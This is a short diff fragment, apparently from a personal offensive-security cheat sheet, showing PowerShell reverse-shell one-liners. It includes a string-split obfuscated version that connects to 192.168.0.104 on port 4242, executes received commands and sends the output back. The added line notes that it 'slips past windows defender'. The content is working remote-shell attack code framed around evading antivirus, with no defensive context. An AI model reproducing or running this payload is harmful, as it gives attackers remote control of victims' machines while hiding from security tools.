@@ -12,6 +12,7 @@ powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('192.168.0
 
 OBFUSCATED COMMAND 
 $client = &('New-O'+'bje'+'ct') System.Net.Sockets.TCPClient(("{0}{2}{1}{3}" -f '19','168','2.','.0.104'),4242);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|.('%'){0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (.('N'+'ew-Obje'+'ct') -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (.('i'+'ex') $data 2>&1 | .('Ou'+'t-'+'Strin'+'g') );$sendback2 = $sendback + 'PS ' + (.('pw'+'d')).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()
+(slips past windows defender I think?)
 
 ===tools===
 WINDOWS:
